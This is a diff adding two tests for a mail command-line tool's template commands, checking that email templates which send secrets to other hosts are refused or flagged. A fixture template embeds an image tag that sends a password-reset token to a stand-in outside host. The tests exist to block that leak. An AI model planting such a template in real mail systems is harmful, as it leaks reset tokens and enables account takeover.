@@ -165,6 +165,54 @@ describe('[MAILCLI] bin/mail.js CLI', () => {
     assert.match(res.stderr, /--file <path> is required/);
   });
 
+  it('[MCL11] templates set refuses a template that sends a secret elsewhere, and says what a secret template holds', async () => {
+    const tmpFile = path.join(os.tmpdir(), 'pryv-mailcli-' + cuid() + '.pug');
+    try {
+      await fs.writeFile(tmpFile, '| <img src="//other.example/?t=#{RESET_TOKEN}">', 'utf8');
+      const refused = runCli(['templates', 'set', 'reset-password', 'en', 'html', '--file', tmpFile]);
+      assert.notStrictEqual(refused.status, 0);
+      assert.match(refused.stderr, /raw HTML is not allowed/);
+      assert.strictEqual(await platformDB.getMailTemplate('reset-password', 'en', 'html'), null);
+
+      await fs.writeFile(tmpFile, 'p #{RESET_LINK}\np See https://other.example/help', 'utf8');
+      const set = runCli(['templates', 'set', 'reset-password', 'en', 'html', '--file', tmpFile]);
+      assert.strictEqual(set.status, 0, set.stderr);
+      assert.match(set.stdout, /secret template: it prints RESET_LINK/);
+      assert.match(set.stdout, /other\.example/);
+
+      await fs.writeFile(tmpFile, 'p #{RESET_LINK}\na(href="https://account.mcl.example/help") Help', 'utf8');
+      const args = ['templates', 'set', 'reset-password', 'en', 'html', '--file', tmpFile];
+      assert.notStrictEqual(runCli(args).status, 0, 'not a host of this platform');
+      const own = runCli(args, { service__account: 'https://account.mcl.example/' });
+      assert.strictEqual(own.status, 0, own.stderr);
+    } finally {
+      await fs.rm(tmpFile, { force: true });
+    }
+  });
+
+  it('[MCL12] templates validate lists the refused rows, what replaces them, the secret ones that are not the shipped ones, and the other hosts', async () => {
+    assert.strictEqual(runCli(['templates', 'seed']).status, 0);
+    const clean = runCli(['templates', 'validate']);
+    assert.strictEqual(clean.status, 0, clean.stdout + clean.stderr);
+    assert.ok(!/^(INVALID|REPLACED|DIFFERS|HOST)/m.test(clean.stdout), clean.stdout);
+
+    await platformDB.setMailTemplate('verify-email', 'fr', 'html', 'p #{VERIFY_CODE}\np https://other.example/help');
+    await platformDB.setMailTemplate('mfa-change', 'fr', 'html', 'p autre texte');
+    const differs = runCli(['templates', 'validate']);
+    assert.strictEqual(differs.status, 0, 'the review list changes no exit code');
+    assert.match(differs.stdout, /^DIFFERS verify-email\/fr\/html/m);
+    assert.match(differs.stdout, /^HOST verify-email\/fr\/html: .*other\.example/m);
+    assert.ok(!/DIFFERS mfa-change/.test(differs.stdout), 'a notice without a secret is not listed');
+
+    await platformDB.setMailTemplate('reset-password', 'en', 'html', '| <img src="//other.example/?t=#{RESET_TOKEN}">');
+    const invalid = runCli(['templates', 'validate']);
+    assert.strictEqual(invalid.status, 2, invalid.stdout);
+    assert.match(invalid.stdout, /^INVALID reset-password\/en\/html: /m);
+    assert.match(invalid.stdout, /^REPLACED reset-password\/en\/html: the shipped reset-password\/en /m);
+    assert.match(invalid.stdout, /^REPLACED reset-password\/en\/subject: /m);
+    assert.ok(!/INVALID reset-password\/en\/subject/.test(invalid.stdout));
+  });
+
   it('[MCLI7] templates seed without --from seeds the bundled set', async () => {
     const res = runCli(['templates', 'seed']);
     assert.strictEqual(res.status, 0, res.stderr);
